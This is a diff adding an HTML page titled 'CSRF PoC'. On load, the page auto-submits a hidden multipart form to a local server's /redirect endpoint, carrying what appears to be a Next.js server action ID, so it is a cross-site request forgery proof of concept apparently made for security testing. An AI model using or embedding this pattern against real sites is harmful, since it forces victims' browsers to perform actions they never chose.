@@ -1,0 +1,31 @@
+<!DOCTYPE html>
+
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta http-equiv="Cross-Origin-Opener-Policy" content="same-origin">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>CSRF PoC</title>
+
+</head>
+<body>
+
+  <form action="http://localhost:3000/redirect" id="autoForm" method="post" enctype="multipart/form-data">
+
+  <input type="hidden" name="$ACTION_ID_00d002f214185ae7a9e2b62d43a53596b4e7cdac64" value="" />
+
+  
+
+
+
+<button type="submit">Send</button>
+
+</form>
+<script>
+  window.onload = function () {
+    document.getElementById("autoForm").submit();
+  };
+</script>
+
+</body>
+</html>
